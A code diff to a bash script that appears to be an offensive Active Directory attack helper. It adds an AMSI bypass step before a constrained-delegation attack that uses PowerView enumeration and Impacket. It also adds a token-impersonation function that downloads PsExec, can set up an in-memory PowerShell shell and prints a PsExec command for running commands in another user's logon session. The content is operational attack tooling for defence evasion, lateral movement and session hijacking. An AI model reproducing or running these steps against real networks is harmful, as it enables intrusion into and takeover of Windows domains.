@@ -845,7 +845,21 @@ perform_unconstrained_delegation_windows() {
 }
 
 perform_constrained_delegation_linux() {
+    get_amsi_bypass
     download_powerview    
     echo "Get-DomainUser -TrustedToAuth | foreach-object { \$_.samaccountname; \$_.'msds-allowedtodelegateto'; \$_.useraccountcontrol }"
     run_impacket_constrained_delegation
+}
+
+perform_impersonating_authentication_token() {
+    download_psexec
+    echo 'query user'
+    if [[ -z $target_session ]]; then
+        target_session=1
+        echo "Target session not set, using default: $target_session"
+    fi
+    if [[ -z $cmd ]]; then
+        create_powershell_interactive_shell_memory
+    fi
+    echo ".\PsExec.exe -accepteula -i $target_session '$cmd'"
 }
